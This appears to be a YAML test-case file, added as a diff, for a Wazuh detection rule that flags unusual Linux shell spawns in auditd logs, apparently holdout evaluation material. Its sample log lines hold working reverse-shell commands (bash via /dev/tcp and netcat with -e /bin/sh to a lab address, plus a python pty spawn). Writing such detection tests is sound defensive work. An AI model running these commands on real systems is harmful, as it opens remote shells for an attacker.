@@ -1,0 +1,53 @@
+rule_id: 100206
+name: Unusual shell spawned on Linux
+technique: T1059.004
+tactic: Execution
+platform: linux
+split: holdout
+log_source: auditd execve (/var/log/audit/audit.log)
+attack_script: attacks/linux/T1059.004-unix-shell-unusual.sh
+rule_file: rules/execution.xml
+status: drafted  # pending wazuh-logtest on wazuh01
+
+notes: >
+  Holdout rule. Inspects auditd execve events keyed execve_cmd or execve_root
+  for reverse-shell or suspicious inline interpreter patterns.
+
+test_cases:
+  - name: bash interactive reverse shell via /dev/tcp
+    expect_match: true
+    expect_rule_id: 100206
+    expect_level: 10
+    audit_key: execve_cmd
+    raw_execve: 'type=EXECVE msg=audit(1797921110.450:401): argc=3 a0="bash" a1="-c" a2="bash -i >& /dev/tcp/192.168.56.99/4444 0>&1"'
+
+  - name: python3 inline pty/socket shell
+    expect_match: true
+    expect_rule_id: 100206
+    expect_level: 10
+    audit_key: execve_cmd
+    raw_execve: 'type=EXECVE msg=audit(1797921110.450:402): argc=3 a0="python3" a1="-c" a2="import pty; pty.spawn(\"/bin/bash\")"'
+
+  - name: netcat with -e shell
+    expect_match: true
+    expect_rule_id: 100206
+    expect_level: 10
+    audit_key: execve_cmd
+    raw_execve: 'type=EXECVE msg=audit(1797921110.450:403): argc=4 a0="nc" a1="192.168.56.99" a2="4444" a3="-e" a4="/bin/sh"'
+
+  - name: base64 decode execution
+    expect_match: true
+    expect_rule_id: 100206
+    expect_level: 10
+    audit_key: execve_root
+    raw_execve: 'type=EXECVE msg=audit(1797921110.450:404): argc=2 a0="base64" a1="-d"'
+
+  - name: normal ls command (benign)
+    expect_match: false
+    audit_key: execve_cmd
+    raw_execve: 'type=EXECVE msg=audit(1797921110.450:405): argc=2 a0="ls" a1="-la"'
+
+  - name: normal tail audit.log (benign)
+    expect_match: false
+    audit_key: execve_cmd
+    raw_execve: 'type=EXECVE msg=audit(1797921110.450:406): argc=4 a0="tail" a1="-n" a2="5" a3="/var/log/audit/audit.log"'
